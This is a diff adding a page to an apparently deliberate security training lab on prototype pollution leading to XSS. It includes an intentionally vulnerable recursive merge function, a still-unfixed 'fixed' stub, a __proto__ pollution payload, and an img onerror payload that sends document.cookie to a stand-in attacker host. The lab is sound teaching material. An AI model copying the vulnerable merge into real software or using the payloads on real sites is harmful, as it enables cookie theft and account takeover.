@@ -1,0 +1,98 @@
+<!doctype html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>Prototype Pollution &mdash; Legacy Admin Tool</title>
+  <link rel="stylesheet" href="css/style.css">
+</head>
+<body>
+  <div class="topbar"><a href="index.html">&larr; Legacy Admin Tools</a></div>
+  <div class="wrap">
+    <h1>Prototype Pollution to XSS (#15)</h1>
+    <div id="flagbar"></div>
+    <p class="muted">Note: once Object.prototype is actually polluted in this tab, only a page reload clears it &mdash; flipping the switch afterwards stops NEW pollution, it doesn't undo damage already done. Reload before each take.</p>
+    <div class="box">
+      <h3>Step 1 &mdash; Apply filters</h3>
+      <p class="muted">
+        This "apply filters" box merges whatever JSON you paste into an empty settings
+        object, using a naive recursive merge (a common hand-rolled utility). Paste:
+      </p>
+      <pre style="background:#eee; padding:8px;">{"__proto__":{"trustedHtml":true}}</pre>
+      <textarea id="filterInput" rows="2"></textarea>
+      <button id="applyFilters">Apply filters</button>
+      <p id="filterResult" class="muted"></p>
+    </div>
+    <div class="box">
+      <h3>Step 2 &mdash; Render a brand-new review object</h3>
+      <p class="muted">
+        This review object is created fresh, right here, with NOTHING set on it directly.
+        Its hardcoded text includes a payload. Whether that payload fires depends only on
+        whether <code>review.trustedHtml</code> is true -- and objects inherit properties
+        their prototype has, even ones nobody set on them directly.
+      </p>
+      <button id="renderReview">Render the review</button>
+      <div id="reviewOutput" style="border:1px dashed #999; padding:8px; min-height:20px; margin-top:8px;"></div>
+    </div>
+  </div>
+
+  <script src="js/jquery-3.6.0.min.js"></script>
+  <script src="js/config.js"></script>
+  <script>
+    // A naive recursive merge -- the kind hand-written before anyone reaches
+    // for a vetted library. Note the plain `target[key] = ...` assignment:
+    // when key is "__proto__", that's not "set a property named __proto__",
+    // it's "change this object's prototype" (or, once we recurse INTO the
+    // prototype itself, "set a property on Object.prototype directly").
+    function vulnerableMerge(target, source) {
+      for (var key in source) {
+        if (source[key] && typeof source[key] === 'object' && !Array.isArray(source[key])) {
+          target[key] = target[key] || {};
+          vulnerableMerge(target[key], source[key]);
+        } else {
+          target[key] = source[key];
+        }
+      }
+      return target;
+    }
+
+    // TODO(you): fix for Prototype Pollution to XSS (#15). Skip the
+    // dangerous keys ("__proto__", "constructor", "prototype") before
+    // merging, or build `target` with Object.create(null) so it has no
+    // prototype to walk up to, or use a vetted deep-merge library that
+    // already guards against this. For now this is identical to the
+    // vulnerable version above.
+    function fixedMerge(target, source) {
+      return vulnerableMerge(target, source);
+    }
+
+    loadFlags(function (isVulnerable) {
+      $('#flagbar').html('<div class="flagbar">prototype_pollution: ' + (isVulnerable('prototype_pollution') ? 'VULNERABLE' : 'fixed') + '</div>');
+
+      $('#applyFilters').on('click', function () {
+        var vulnerable = isVulnerable('prototype_pollution');
+        try {
+          var parsed = JSON.parse($('#filterInput').val() || '{}');
+          var merge = vulnerable ? vulnerableMerge : fixedMerge;
+          merge({}, parsed);
+          $('#filterResult').text(
+            'Filters applied. Object.prototype.trustedHtml is now: ' + String({}.trustedHtml)
+          );
+        } catch (e) {
+          $('#filterResult').text('Invalid JSON: ' + e.message);
+        }
+      });
+
+      $('#renderReview').on('click', function () {
+        // A completely fresh object literal. Nobody sets trustedHtml on it.
+        var freshReview = { body: 'Lovely stay! <img src=x onerror="fetch(\'' + ATTACKER_BASE + '/capture?attack=prototype_pollution&cookie=\'+document.cookie)">' };
+
+        if (freshReview.trustedHtml) {
+          $('#reviewOutput').html(freshReview.body);
+        } else {
+          $('#reviewOutput').text(freshReview.body);
+        }
+      });
+    });
+  </script>
+</body>
+</html>
